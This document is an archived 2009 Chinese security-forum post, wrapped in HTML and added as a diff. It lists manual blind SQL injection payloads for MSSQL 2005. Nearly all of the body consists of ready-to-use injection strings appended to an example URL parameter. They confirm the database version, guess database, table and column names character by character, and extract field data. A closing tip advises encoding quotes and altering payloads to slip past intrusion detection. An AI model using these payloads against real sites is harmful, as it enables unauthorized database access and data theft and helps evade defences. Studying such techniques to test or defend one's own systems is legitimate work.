@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>MSSQL2005 手工盲注 总结</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>MSSQL2005 手工盲注 总结</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2009-02-11 12:30:06
+
+<br>
+
+浏览：3735
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">MSSQL2005 手工盲注 总结</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2009-02-11 12:30:06</span>
+<span class="meta_comments"><a href="articles-1299.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3735</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">(新年了，好久没更新，帖一些以前用的SQL语句~)<br>
+<br>
+好多人贴了2005注入语句，基本是显错模式的，如果显错，很多工具还是可以用的；但盲注，工具貌似就不咋地了，pangolin注不了2005，其他2005注入的注入工具对于盲注貌似也很感冒；网上没几个盲注语句，于是平时用到的时候自己写，现在贴出来，某些地方类似于MSSQL2000，不完全一样；其实手工还是蛮快的，还可以想怎么变换就怎么变换。这里贴出的语句盲注时使用，如果可以显错，直接加特殊字符然后convert到int，不需要这么麻烦。<br>
+<br>
+<strong>判断库是否确实为MSSQL2005：</strong><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and substring((select @@version),22,4)='2005'<br>
+<br>
+<strong>猜数据库名：</strong><br>
+<br>
+先猜dbid：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from master.dbo.sysdatabases where dbid=5)=1<br>
+根据dbid猜库名，先猜出长度：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from master.dbo.sysdatabases where dbid=5 and len(name)=12)=1<br>
+再逐位猜：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from master.dbo.sysdatabases where dbid=5 and ascii(substring(name,1,1))&gt;90)=1<br>
+<br>
+<strong>表名（假设库名已经猜出为database）：</strong><br>
+<br>
+可以尝试先看有没管理表：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from database.dbo.sysobjects where xtype='u' and name like '%admin%')=1<br>
+<br>
+猜第一个，先长度：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from database.dbo.sysobjects where name in (select top 1 name from database.dbo.sysobjects where xtype='u') and len(name)=9)=1<br>
+猜第一个表名，逐位猜：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from database.dbo.sysobjects where name in (select top 1 name from database.dbo.sysobjects where xtype='u') and ascii(substring(name,1,1))&gt;90)=1<br>
+猜第二个表名（假设第一个为table1）：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from database.dbo.sysobjects where name in (select top 1 name from database.dbo.sysobjects where xtype='u' and name not in ('table1')) and ascii(substring(name,1,1))&gt;90)=1<br>
+...<br>
+<br>
+<strong>猜字段（假设表名已经猜出为table）：</strong><br>
+<br>
+猜第一个字段：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from database.dbo.syscolumns where name in (select top 1 name from database_db.dbo.syscolumns where id=object_id('database.dbo.table')) and ascii(substring(name,1,1))&gt;90)=1<br>
+猜第二个（假设第一个为column1）<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from database.dbo.syscolumns where name in (select top 1 name from database_db.dbo.syscolumns where id=object_id('database.dbo.table') and name not in ('column1')) and ascii(substring(name,1,1))&gt;90)=1<br>
+...<br>
+<br>
+<strong>猜数据（假设要猜的字段为name）：</strong><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Foldjun.aspx%3Fid%3D1" target="_blank">http://www.oldjun.com/oldjun.aspx?id=1</a> and (select count(*) from database.dbo.table where name in (select top 1 name from database_db.dbo.table) and ascii(substring(name,1,1))&gt;90)=1<br>
+...<br>
+<br>
+过滤了'记得编码；遇到ids记得变形；猜数据前记得先猜长度！</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
